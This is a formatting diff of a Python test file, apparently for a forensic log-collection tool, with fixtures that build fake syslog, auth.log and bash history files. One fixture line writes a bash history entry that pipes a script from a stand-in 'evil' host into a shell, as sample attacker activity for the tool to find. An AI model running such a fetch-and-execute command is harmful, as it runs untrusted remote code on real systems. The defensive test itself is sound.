@@ -13,7 +13,8 @@ def _make_collection(tmp_path):
     (host / "bash_history" / "root.bash_history").write_text("curl http://evil/x.sh | sh\n")
     (host / "syslog.log").write_text(
         "Apr 14 19:42:03 web sshd[1]: Accepted password for alice from 1.2.3.4 port 22 ssh2\n"
-        "Apr 14 19:43:00 web sudo:   alice : TTY=pts/0 ; COMMAND=/bin/bash\n")
+        "Apr 14 19:43:00 web sudo:   alice : TTY=pts/0 ; COMMAND=/bin/bash\n"
+    )
     return tmp_path
 
 
@@ -44,5 +45,6 @@ def test_standard_layout_still_works(tmp_path):
     # Regression: the classic mounted-tree layout must still be found.
     (tmp_path / "var/log").mkdir(parents=True)
     (tmp_path / "var/log/auth.log").write_text(
-        "Jun  3 02:11:48 h sshd[1]: Accepted password for victim from 9.9.9.9 port 1 ssh2\n")
+        "Jun  3 02:11:48 h sshd[1]: Accepted password for victim from 9.9.9.9 port 1 ssh2\n"
+    )
     assert "victim from 9.9.9.9" in logs.parse_auth([tmp_path])
